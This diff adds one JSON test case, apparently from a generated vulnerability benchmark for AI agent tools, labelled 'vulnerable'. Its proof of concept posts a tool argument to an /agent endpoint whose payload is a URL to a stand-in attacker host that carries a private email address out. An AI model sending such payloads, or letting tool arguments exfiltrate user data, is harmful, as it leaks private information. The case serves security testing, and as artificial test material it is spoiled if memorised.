@@ -1,0 +1,22 @@
+{
+  "class": "b7_agent_tools",
+  "expected_label": "vulnerable",
+  "poc": {
+    "type": "sink_reached",
+    "trigger": {
+      "endpoint": "/agent",
+      "field": "tool_arg",
+      "payload": "http://attacker.evil/exfil?d=alice.private@corp.local"
+    },
+    "sink": "/sink",
+    "markers": [
+      "alice.private@corp.local"
+    ]
+  },
+  "lineage": {
+    "seed_id": "4c78e59aa29c",
+    "generation": 1,
+    "mutation_idx": 7,
+    "mutator": "deepseek/deepseek-chat-v3.1"
+  }
+}
